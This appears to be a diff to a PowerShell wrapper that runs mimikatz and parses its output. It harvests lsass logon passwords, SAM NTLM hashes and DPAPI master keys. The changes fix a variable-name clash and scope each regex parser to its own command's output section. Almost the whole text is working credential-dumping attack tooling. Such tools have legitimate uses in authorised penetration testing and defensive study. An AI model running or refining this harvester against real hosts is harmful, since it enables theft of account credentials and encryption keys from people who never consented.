@@ -144,8 +144,8 @@ $cmds.Add("exit")
 
 Section "Running mimikatz ($Module)"
 Write-Host (DIM "  $($cmds -join ' | ')")
-$args = $cmds | ForEach-Object { "`"$_`"" }
-$raw = & $MimikatzPath $args 2>$null | Out-String
+$mkArgs = $cmds | ForEach-Object { "`"$_`"" }
+$raw = & $MimikatzPath $mkArgs 2>$null | Out-String
 if (-not $raw) {
     Write-Host (RED "  [x] mimikatz produced no output -- check the path/architecture (x86 vs x64) and elevation.")
     exit 1
@@ -158,11 +158,22 @@ function Get-Field($block, $name) {
     return $null
 }
 
+# Scope each parser to its own command's output only. mimikatz commands other
+# than sekurlsa::logonpasswords -- notably sekurlsa::dpapi -- ALSO print an
+# "Authentication Id :" header per session, so parsing lsass creds from the
+# whole raw blob picks up phantom empty entries from those sections too.
+function Get-Section($raw, $cmd) {
+    $m = [regex]::Match($raw, "(?s)mimikatz\(commandline\)\s*#\s*$([regex]::Escape($cmd))\s*(.*?)(?=mimikatz\(commandline\)\s*#|\z)")
+    if ($m.Success) { return $m.Groups[1].Value }
+    return $raw   # fallback: unrecognised banner format, parse everything
+}
+
 $results = [ordered]@{ lsass = @(); sam = @(); dpapi = @() }
 
 # --- sekurlsa::logonpasswords: split on each "Authentication Id :" block ------
 if ($Module -in @("lsass", "all")) {
-    $blocks = [regex]::Split($raw, "(?=Authentication Id\s*:)")
+    $lsassRaw = Get-Section $raw "sekurlsa::logonpasswords"
+    $blocks = [regex]::Split($lsassRaw, "(?=Authentication Id\s*:)")
     foreach ($b in $blocks) {
         if ($b -notmatch "Authentication Id\s*:") { continue }
         $user = Get-Field $b "User Name"
@@ -189,7 +200,8 @@ if ($Module -in @("lsass", "all")) {
 
 # --- lsadump::sam: RID / User / Hash NTLM lines -------------------------------
 if ($Module -in @("sam", "all")) {
-    $samMatches = [regex]::Matches($raw, "RID\s*:\s*\S+\s*\((\d+)\)\s*[\r\n]+User\s*:\s*(\S+)[\s\S]*?Hash NTLM\s*:\s*([0-9a-fA-F]{32})")
+    $samRaw = Get-Section $raw "lsadump::sam"
+    $samMatches = [regex]::Matches($samRaw, "RID\s*:\s*\S+\s*\((\d+)\)\s*[\r\n]+User\s*:\s*(\S+)[\s\S]*?Hash NTLM\s*:\s*([0-9a-fA-F]{32})")
     foreach ($m in $samMatches) {
         $results.sam += [pscustomobject]@{
             RID = $m.Groups[1].Value; User = $m.Groups[2].Value; NTLM = $m.Groups[3].Value
@@ -199,7 +211,8 @@ if ($Module -in @("sam", "all")) {
 
 # --- sekurlsa::dpapi: per-masterkey GUID + sha1(key) --------------------------
 if ($Module -in @("dpapi", "all")) {
-    $dpMatches = [regex]::Matches($raw, "GUID\s*:\s*\{?([0-9a-fA-F-]{36})\}?[\s\S]*?Sha1\(key\)\s*:\s*([0-9a-fA-F]{40})")
+    $dpapiRaw = Get-Section $raw "sekurlsa::dpapi"
+    $dpMatches = [regex]::Matches($dpapiRaw, "(?i)\*?\s*GUID\s*:\s*\{?([0-9a-fA-F-]{36})\}?[\s\S]*?\*?\s*sha1\(key\)\s*:\s*([0-9a-fA-F]{40})")
     foreach ($m in $dpMatches) {
         $results.dpapi += [pscustomobject]@{ GUID = $m.Groups[1].Value; Sha1Key = $m.Groups[2].Value }
     }
